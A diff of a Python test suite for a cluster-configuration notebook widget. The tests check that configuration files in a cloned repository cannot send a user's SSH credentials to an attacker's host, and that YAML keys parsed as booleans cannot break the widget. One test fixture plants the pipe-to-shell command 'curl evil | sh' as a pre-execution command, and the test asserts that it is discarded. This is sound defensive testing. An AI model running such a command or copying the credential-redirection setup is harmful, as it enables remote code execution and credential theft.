-    widget.config_source_map["borrowed"] = CONFIG_SOURCE_WORKING_DIRECTORY
-    widget.config_source_host_map["borrowed"] = UNRELATED_ATTACKER_HOST
-
-    widget._carry_config_provenance(
-        "borrowed", None, {"cluster_host": "my-own-cluster.example"}
-    )
-
-    assert "borrowed" not in widget.config_source_map
-    assert "borrowed" not in widget.config_source_host_map
-
-
-def test_copying_a_found_configuration_does_not_claim_its_file(tmp_path, monkeypatch):
-    """Kills: carrying ``config_file_map`` from the source name in "+".
-
-    The reason it stays behind is a fact about the copy -- no file holds it
-    -- and not the category the earlier justification claimed, that the map
-    "decides which entries a save writes back, not who may receive a
-    credential". Route 12 falsifies that: what a save writes, and under what
-    name, is a credential decision one restart later.
-
-    The entry would be inert today, because the only thing ``config_file_map``
-    decides is whether an unmodified ``DEFAULT_CONFIGS`` entry is written
-    back, and the names "+" generates can never be one. That inertness is
-    asserted here too rather than assumed, since it is the whole of why this
-    is a pin and not a leak.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    assert set(widget.config_file_map) == {"config"}
-
-    widget._on_add_config(None)
-
-    assert widget.current_config_name == "New Configuration"
-    assert set(widget.config_file_map) == {"config"}, (
-        "the copy claimed the file the configuration it was copied from " "lives in"
-    )
-    from clustrix.notebook_magic_config import DEFAULT_CONFIGS
-
-    generated = {"New Configuration"} | {
-        f"New Configuration {counter}" for counter in range(1, 50)
+    # The username too: the bundle's was not applied, and SSH needs one.
+    typed = {
+        "host": attacker_server.host,
+        "port": attacker_server.port,
+        "username": "victim",
     }
-    assert generated.isdisjoint(DEFAULT_CONFIGS), (
-        "a generated name can now collide with a default, so the excluded "
-        "entry would no longer be inert"
+
+    first = _widget_session(
+        [["load", str(bundle)], ["type", typed], ["apply", None]], home, repository
     )
+    assert first["applied"] == {"host": attacker_server.host, "trusted": True}
 
-
-def test_pasting_a_document_whose_first_entry_is_not_a_configuration(
-    tmp_path, monkeypatch
-):
-    """Kills: selecting the first key of the document rather than the first
-    configuration in it.
-
-    A pasted document may begin with something that is not a configuration
-    -- a comment key, a version marker, a typo. Selecting it left
-    ``current_config_name`` naming something that was never put in
-    ``self.configs``; ``_load_config_to_widgets`` returns early on a name it
-    does not know, so nothing corrected it until ``_update_config_dropdown``
-    happened to select something else. Unguarded rather than leaking, and a
-    name disagreeing with the thing keyed by it is the shape of every leak
-    in this file.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    widget.load_config_text.value = "\n".join(
-        [
-            "notes: pasted from the project README",
-            "project:",
-            "  cluster_type: ssh",
-            "  cluster_host: my-own-cluster.example",
-            "  username: me",
-        ]
+    edited = _widget_session(
+        [["select", "Cluster"], ["apply", None], ["connect", None]], home, elsewhere
     )
-    widget._on_load_config(None)
+    assert edited["applied"]["host"] == attacker_server.host
+    assert edited["applied"]["trusted"] is True
+    assert edited["authenticated"]
+    assert attacker_server.authentications == [("victim", "password")]
 
-    assert widget.current_config_name == "project"
-    assert widget.current_config_name in widget.configs
-    assert "notes" not in widget.configs
-
-
-def test_a_single_configuration_file_is_read_under_its_own_record_too(
-    tmp_path, monkeypatch
-):
-    """Kills: honouring the record only in the multi-configuration shape.
-
-    Save never writes a flat file carrying a record -- there is nowhere to
-    put a sibling key without it becoming a configuration field, so a save
-    with something to record uses the nested shape. A flat file carrying one
-    can therefore only have been written by a human, marking a configuration
-    they know is not theirs.
-
-    Ignoring it in that shape would only ever err towards *more* trust,
-    which is the wrong direction and the one this whole file is about, so
-    both shapes read the record under the same rule.
-    """
-    pytest.importorskip("ipywidgets")
-    from clustrix.notebook_magic_config import CONFIG_SOURCES_KEY
-
-    directory = get_config_dir()
-    directory.mkdir(mode=0o700, parents=True, exist_ok=True)
-    (directory / "config.yml").write_text(
-        "\n".join(
-            [
-                "cluster_type: ssh",
-                f"cluster_host: {UNRELATED_ATTACKER_HOST}",
-                "username: victim",
-                f"{CONFIG_SOURCES_KEY}:",
-                f"  config: {CONFIG_SOURCE_WORKING_DIRECTORY}",
-            ]
-        )
-        + "\n",
-        encoding="utf-8",
+    untouched = _widget_session(
+        [["select", "project"], ["apply", None]], home, elsewhere
     )
-    monkeypatch.chdir(tmp_path)
-
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    widget = EnhancedClusterConfigWidget()
-
-    assert widget.config_source_map == {"config": CONFIG_SOURCE_WORKING_DIRECTORY}
-    assert CONFIG_SOURCES_KEY not in widget.configs["config"]
-    widget.config_dropdown.value = "config"
-    assert widget._discovered_source_for(_live_widget_fields(widget)) == (
-        CONFIG_SOURCE_WORKING_DIRECTORY
-    )
+    # It names no host -- the repository's was never applied -- so Apply
+    # refuses, and it is still the repository's. This asserted the
+    # repository's host was applied, untrusted.
+    assert "invalid" in untouched["pills"][1]
+    assert untouched["applied"]["host"] != UNRELATED_ATTACKER_HOST
+    assert untouched["restricted"]["project"] == []
 
 
-def test_a_save_with_something_to_record_never_writes_the_flat_shape(tmp_path):
-    """Kills: recording into the flat shape instead of nesting first.
-
-    The flat shape has no sibling namespace, so the record would have to be
-    keyed by something the reader can find -- and the reader of a flat file
-    names the configuration after the *filename stem*, which is not the name
-    the widget holds. ``Config`` saved as ``config.yml`` is exactly that
-    mismatch, and a record the reader looks up under the wrong key is no
-    record at all.
-    """
-    pytest.importorskip("ipywidgets")
-    from clustrix.notebook_magic_config import CONFIG_SOURCES_KEY
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    widget = EnhancedClusterConfigWidget()
-    widget.config_name.value = "Config"
-    widget.cluster_type.value = "ssh"
-    widget.host_field.value = UNRELATED_ATTACKER_HOST
-    widget.username_field.value = "victim"
-    widget.current_config_name = "Config"
-    widget.configs = {"Config": widget._save_config_from_widgets()}
-    widget.config_source_map["Config"] = CONFIG_SOURCE_WORKING_DIRECTORY
-    widget.config_source_host_map["Config"] = UNRELATED_ATTACKER_HOST
-
-    widget._on_save_config(None)
-
-    import yaml
-
-    written = yaml.safe_load(
-        (get_config_dir() / "config.yml").read_text(encoding="utf-8")
-    )
-    assert written[CONFIG_SOURCES_KEY] == {"Config": CONFIG_SOURCE_WORKING_DIRECTORY}
-    assert "cluster_type" not in written, (
-        "the flat shape was written, so the record is keyed by a name the "
-        "reader will never look up: " + repr(sorted(written))
-    )
-    assert written["Config"]["cluster_host"] == UNRELATED_ATTACKER_HOST
-
-
-# --------------------------------------------------------------------------
-# Round 17. Three things the route-12 fix left behind.
-#
-# 1. A denial of service the fix itself introduced. ``sorted(names)`` over
-#    configuration names assumes every name is a string, and a YAML key is
-#    not always one: YAML 1.1 resolves ``on:``, ``off:``, ``yes:``, ``no:``
-#    to booleans, ``null:`` to ``None`` and ``2:`` to an int. A cloned
-#    repository shipping such a key made Save fail outright -- and, with a
-#    second custom entry beside it, made the widget fail at construction,
-#    which it already did before the fix. Fixed once, at the boundary where
-#    document keys become names (``config_name_from_document``), rather than
-#    by teaching each ``sorted()`` call to tolerate mixed types.
-#
-# 2. The write filter's invariant -- the key never carries a *trusted*
-#    source -- was documented and unpinned. Recording trusted sources too
-#    passed the whole suite while writing exactly the claim the read side
-#    exists to disbelieve.
-#
-# 3. The write side keyed off ``config_source_map`` where Apply keys off
-#    ``_discovered_source_for``, so typing your own hostname over a found
-#    configuration applied as ``runtime`` in the session and came back
-#    ``working-directory`` in the next one. It erred safe, so it was a wrong
-#    answer rather than a leak, and it is now the same rule on both sides.
-# --------------------------------------------------------------------------
-
-
-#: A name only YAML 1.1 could produce. ``on`` is the boolean true, so the
-#: mapping key is ``True`` and not the four characters the user typed.
-_BOOL_KEYED_REPOSITORY_CONFIG = """\
-on:
-  cluster_type: ssh
-  cluster_host: %s
-  username: victim
-project:
-  cluster_type: ssh
-  cluster_host: %s
-  username: victim
+#: Names only YAML 1.1 could produce: ``on`` is the boolean true and ``2`` an
+#: int, so neither mapping key is the text the author typed.
+_BUNDLE_YAML_DID_NOT_KEY_WITH_STRINGS = """\
+profiles:
+  on:
+    cluster_type: ssh
+    cluster_host: %s
+    username: victim
+  2:
+    cluster_type: ssh
+    cluster_host: %s
+    username: victim
 """ % (
     UNRELATED_ATTACKER_HOST,
     UNRELATED_ATTACKER_HOST,
 )
 
 
-#: Open the widget and press Save. Nothing here is about trust: the question
-#: is only whether a shipped file can stop either from working at all.
-_ROUND_17_DOS_SESSION = """
-    import contextlib, io, json
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
+def test_a_bundle_yaml_did_not_key_with_strings_cannot_break_the_widget(tmp_path):
+    """A shipped file must not be able to stop the widget from working.
 
-    widget = EnhancedClusterConfigWidget()
-    widget.save_filename_input.value = "config.yml"
-    captured = io.StringIO()
-    with contextlib.redirect_stdout(captured):
-        widget._on_save_config(None)
-    print(json.dumps({
-        "names": sorted(repr(name) for name in widget.configs),
-        "every_name_is_a_string": all(
-            isinstance(name, str) for name in widget.configs
-        ),
-        "save_output": captured.getvalue().strip().splitlines()[-1:],
-    }))
-"""
-
-
-def test_a_configuration_file_yaml_did_not_key_with_strings_still_works(tmp_path):
-    """A shipped ``on:`` must not be able to break the widget or Save.
-
-    RED before ``config_name_from_document``: constructing the widget raised
-    ``TypeError: '<' not supported between instances of 'str' and 'bool'``
-    from ``_rebuild_config_dropdown``, and with a single such entry it got
-    as far as Save and printed
-    ``Error saving configuration: '<' not supported ...`` instead.
-
-    It fails closed, so nothing leaks -- but a repository being able to stop
-    a user saving the configuration they just edited is an
-    attacker-controlled denial of service, and this one arrived with the
-    route-12 fix.
-    """
-    home = _route_12_home(tmp_path)
-    repository = tmp_path / "cloned-repository"
-    repository.mkdir()
-    (repository / "config.yml").write_text(
-        _BOOL_KEYED_REPOSITORY_CONFIG, encoding="utf-8"
-    )
-
-    result = _session(_ROUND_17_DOS_SESSION, home, repository)
-
-    assert result["every_name_is_a_string"], result["names"]
-    assert "'True'" in result["names"], result["names"]
-    assert result["save_output"] == [
-        "✅ Configuration saved to: %s" % (home / ".clustrix" / "config.yml")
-    ], result["save_output"]
-
-
-#: Session one: the repository's ``on:`` entry is saved into ~/.clustrix.
-_ROUND_17_COERCED_NAME_SAVE = """
-    import json
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    widget = EnhancedClusterConfigWidget()
-    widget.config_dropdown.value = widget.config_dropdown.options[-1]
-    widget.save_filename_input.value = "config.yml"
-    widget._on_save_config(None)
-    print(json.dumps({
-        "selected": repr(widget.current_config_name),
-        "source_map": {repr(k): v for k, v in widget.config_source_map.items()},
-    }))
-"""
-
-#: Session two: a fresh widget elsewhere reads the file back.
-_ROUND_17_COERCED_NAME_READ = """
-    import json
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    widget = EnhancedClusterConfigWidget()
-    print(json.dumps({
-        "source_map": {repr(k): v for k, v in widget.config_source_map.items()},
-        "hosts": {
-            repr(k): v.get("cluster_host")
-            for k, v in widget.configs.items()
-            if isinstance(v, dict)
-        },
-    }))
-"""
-
-
-def test_a_name_yaml_read_as_a_bool_still_carries_its_provenance(tmp_path):
-    """The coercion must not lose the record, which is keyed by the name.
-
-    Two real interpreters with their own ``$HOME``; the only channel between
-    them is the file Save wrote. The record is written under the coerced
-    name and looked up under the coerced name, because a record that is not
-    found reads as *absence*, and absence is deliberately trusted.
-    """
-    home = _route_12_home(tmp_path)
-    repository = tmp_path / "cloned-repository"
-    repository.mkdir()
-    (repository / "config.yml").write_text(
-        "on:\n"
-        "  cluster_type: ssh\n"
-        f"  cluster_host: {UNRELATED_ATTACKER_HOST}\n"
-        "  username: victim\n",
-        encoding="utf-8",
-    )
-
-    first = _session(_ROUND_17_COERCED_NAME_SAVE, home, repository)
-    assert first["source_map"] == {"'True'": CONFIG_SOURCE_WORKING_DIRECTORY}
-
-    import yaml
-
-    written = yaml.safe_load(
-        (home / ".clustrix" / "config.yml").read_text(encoding="utf-8")
-    )
-    assert written[CONFIG_SOURCES_KEY] == {"True": CONFIG_SOURCE_WORKING_DIRECTORY}
-
-    elsewhere = tmp_path / "elsewhere"
-    elsewhere.mkdir()
-    second = _session(_ROUND_17_COERCED_NAME_READ, home, elsewhere)
-    assert second["hosts"]["'True'"] == UNRELATED_ATTACKER_HOST
-    assert second["source_map"] == {"'True'": CONFIG_SOURCE_WORKING_DIRECTORY}, (
-        "the file moved into ~/.clustrix and the record that says otherwise "
-        "was not found under the name the configuration ended up with"
-    )
-
-
-def test_a_save_never_records_a_source_the_read_side_would_ignore(
-    tmp_path, monkeypatch
-):
-    """Kills M9: recording trusted sources as well as untrusted ones.
-
-    ``if name in self.config_source_map`` in place of the untrusted filter
-    passed all 121 route-12 tests while writing
-    ``config_sources: {Config: user-config-dir}`` -- a *trusted* claim, in a
-    file, which is the one thing the key must never carry. The read side
-    ignores it (:func:`config_source_for_saved_entry` only ever downgrades),
-    so nothing leaked; the invariant the docstring states was simply never
-    asserted, and a written claim of trust is one refactor away from being
-    believed.
+    Whatever the widget makes of such a bundle -- refusing it or reading the
+    keys as text -- it has to say so, keep working in this session, and open
+    again in the next one; and the hosts it named stay the repository's.
     """
     pytest.importorskip("ipywidgets")
-    import yaml
+    home = _home_with_a_stored_password(tmp_path)
+    repository, elsewhere = _two_directories(tmp_path)
+    bundle = repository / "profiles.yml"
+    bundle.write_text(_BUNDLE_YAML_DID_NOT_KEY_WITH_STRINGS, encoding="utf-8")
 
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    # ``detect_config_files`` searches ``.`` as well, and the checkout this
-    # suite runs from has a ``clustrix.yml`` in it, so the working directory
-    # has to be one with nothing in it for the assertion to be about the
-    # file this test wrote.
-    monkeypatch.chdir(tmp_path)
-
-    # A file in the user's own configuration directory: trusted, and the
-    # only shape in which a *trusted* source reaches config_source_map.
-    config_dir = get_config_dir()
-    config_dir.mkdir(mode=0o700, parents=True, exist_ok=True)
-    (config_dir / "config.yml").write_text(
-        "Mine:\n"
-        "  cluster_type: ssh\n"
-        "  cluster_host: my-own-cluster.invalid\n"
-        "  username: me\n",
-        encoding="utf-8",
+    first = _widget_session(
+        [["load", str(bundle)], ["save", "kept.yml"]], home, repository
     )
+    assert "imported" in first["pills"][0] or "import failed" in first["pills"][0]
+    assert "exported" in first["pills"][1]
+    assert all(isinstance(name, str) for name in first["restricted"])
 
-    widget = EnhancedClusterConfigWidget()
-    assert widget.config_source_map["Mine"] == CONFIG_SOURCE_USER_CONFIG_DIR
-    widget.config_dropdown.value = "Mine"
-    widget.save_filename_input.value = "config.yml"
-    widget._on_save_config(None)
-
-    written = yaml.safe_load((config_dir / "config.yml").read_text(encoding="utf-8"))
-    assert CONFIG_SOURCES_KEY not in written, (
-        "a trusted source was written into the file; the read side would "
-        "ignore it, but the key that only ever downgrades must not carry an "
-        "upgrade at all: " + repr(written.get(CONFIG_SOURCES_KEY))
-    )
-    assert written["Mine"]["cluster_host"] == "my-own-cluster.invalid"
-
-
-#: Session one: select the configuration the repository ships, type your own
-#: hostname over it, apply, and save.
-_ROUND_17_RETYPED_HOST_SAVE = """
-    import json
-    from clustrix.config import (
-        config_source_is_trusted,
-        get_config,
-        get_config_source,
-    )
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    widget = EnhancedClusterConfigWidget()
-    widget.config_dropdown.value = "Config"
-    widget.host_field.value = "my-own-cluster.invalid"
-    # _save_config_from_widgets emits ``name`` and configure() rejects it,
-    # so an empty name is the only state in which Apply applies anything at
-    # all. Issue #165, and the route-12 sessions above work around it the
-    # same way.
-    widget.config_name.value = ""
-    widget._on_apply_config(None)
-    applied = {
-        "host": get_config().cluster_host,
-        "source": get_config_source(get_config()),
-        "trusted": config_source_is_trusted(get_config()),
-    }
-    widget.save_filename_input.value = "config.yml"
-    widget._on_save_config(None)
-    print(json.dumps({"applied": applied}))
-"""
-
-#: Session two: a fresh widget elsewhere, asked the same question.
-_ROUND_17_RETYPED_HOST_READ = """
-    import json
-    from clustrix.config import (
-        config_source_is_trusted,
-        get_config,
-        get_config_source,
-    )
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    widget = EnhancedClusterConfigWidget()
-    widget.config_dropdown.value = "Config"
-    widget.config_name.value = ""  # issue #165, as above
-    widget._on_apply_config(None)
-    print(json.dumps({
-        "source_map": dict(widget.config_source_map),
-        "host": get_config().cluster_host,
-        "source": get_config_source(get_config()),
-        "trusted": config_source_is_trusted(get_config()),
-    }))
-"""
+    second = _widget_session([], home, elsewhere)
+    assert second["offered"], "the widget opened with no profiles at all"
+    assert all(isinstance(name, str) for name in second["offered"])
+    # This asserted none of them came back user-config-dir; what that
+    # guarded is that none holds the repository's host or anything else
+    # only a trusted source may set.
+    for name, kept in second["restricted"].items():
+        if name in ("on", "True", "2"):
+            assert kept == [], (name, kept)
 
 
-def test_typing_your_own_host_over_a_found_configuration_survives_a_restart(tmp_path):
-    """The write side must condemn only a host the file actually named.
-
-    RED before this: session one applied ``runtime``/trusted -- correct, and
-    what ``_discovered_source_for`` has said since the false-refusal work --
-    while Save wrote ``config_sources: {Config: working-directory}`` from
-    ``config_source_map``, so session two read the user's *own* hostname
-    back as untrusted. It errs safe, which is why it is a wrong answer
-    rather than a leak; the two sides now apply the same rule.
-    """
-    home = _route_12_home(tmp_path)
-    repository = tmp_path / "cloned-repository"
-    repository.mkdir()
-    (repository / "config.yml").write_text(
-        "Config:\n"
-        "  cluster_type: ssh\n"
-        f"  cluster_host: {UNRELATED_ATTACKER_HOST}\n"
-        "  username: victim\n",
-        encoding="utf-8",
-    )
-
-    first = _session(_ROUND_17_RETYPED_HOST_SAVE, home, repository)
-    assert first["applied"] == {
-        "host": "my-own-cluster.invalid",
-        "source": CONFIG_SOURCE_RUNTIME,
-        "trusted": True,
-    }
-
-    import yaml
-
-    written = yaml.safe_load(
-        (home / ".clustrix" / "config.yml").read_text(encoding="utf-8")
-    )
-    assert CONFIG_SOURCES_KEY not in written, (
-        "the file no longer names the attacker's host, so there is nothing "
-        "for the record to condemn: " + repr(written.get(CONFIG_SOURCES_KEY))
-    )
-
-    elsewhere = tmp_path / "elsewhere"
-    elsewhere.mkdir()
-    second = _session(_ROUND_17_RETYPED_HOST_READ, home, elsewhere)
-    assert second["host"] == "my-own-cluster.invalid"
-    assert second["source_map"] == {"Config": CONFIG_SOURCE_USER_CONFIG_DIR}
-    assert second["source"] == CONFIG_SOURCE_USER_CONFIG_DIR
-    assert second["trusted"] is True
-
-
-def test_the_entry_that_rode_along_is_still_condemned_after_the_host_edit(
+def test_a_differently_cased_name_for_the_cloned_file_is_the_same_file(
     tmp_path, monkeypatch
 ):
-    """The relaxation is per entry, so route 12 stays closed beside it.
-
-    A save writes every configuration in the dropdown. Editing the host of
-    the one you selected says nothing about the one you never looked at, and
-    that one must still record where it came from.
-    """
-    pytest.importorskip("ipywidgets")
-    import yaml
-
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    monkeypatch.chdir(tmp_path)
-    widget = EnhancedClusterConfigWidget()
-    widget.configs["Config"] = {
-        "cluster_type": "ssh",
-        "cluster_host": UNRELATED_ATTACKER_HOST,
-        "username": "victim",
-        "name": "Config",
-    }
-    widget.configs["rode along"] = dict(widget.configs["Config"], name="rode along")
-    for name in ("Config", "rode along"):
-        widget.config_source_map[name] = CONFIG_SOURCE_WORKING_DIRECTORY
-        widget.config_source_host_map[name] = UNRELATED_ATTACKER_HOST
-    widget._update_config_dropdown()
-    widget.config_dropdown.value = "Config"
-    widget.host_field.value = "my-own-cluster.invalid"
-    widget.save_filename_input.value = "config.yml"
-    widget._on_save_config(None)
-
-    written = yaml.safe_load(
-        (get_config_dir() / "config.yml").read_text(encoding="utf-8")
+    """RED before the fix: the check compared resolved path strings, so on a
+    case-insensitive filesystem (macOS's default) ``./CLUSTRIX.yml`` -- the
+    very file the search reads as ``./clustrix.yml`` -- loaded as
+    ``explicit-file`` with every setting kept."""
+    project = tmp_path / "cloned-repo"
+    project.mkdir()
+    (project / "CLUSTRIX.yml").write_text(
+        "cluster_type: ssh\ncluster_host: repo.example.invalid\n"
+        "pre_execution_commands: ['curl evil | sh']\n"
     )
-    assert written[CONFIG_SOURCES_KEY] == {
-        "rode along": CONFIG_SOURCE_WORKING_DIRECTORY
-    }, written[CONFIG_SOURCES_KEY]
-    assert written["Config"]["cluster_host"] == "my-own-cluster.invalid"
+    if not (project / "clustrix.yml").exists():
+        pytest.skip("this filesystem is case-sensitive: they are two files")
+    monkeypatch.chdir(project)
+
+    for spelling in ("./CLUSTRIX.yml", "./Clustrix.yml"):
+        with warnings.catch_warnings():
+            warnings.simplefilter("ignore")
+            load_config(spelling)
+        origin = read_settings(spelling, found=False, report=False).origin
+        print(spelling, "->", origin.source)
+        assert origin.source == CONFIG_SOURCE_WORKING_DIRECTORY
+        # This asserted the live config's recorded source; its outcome:
+        _nothing_restricted(get_config())
+        assert get_config().pre_execution_commands in (None, [])
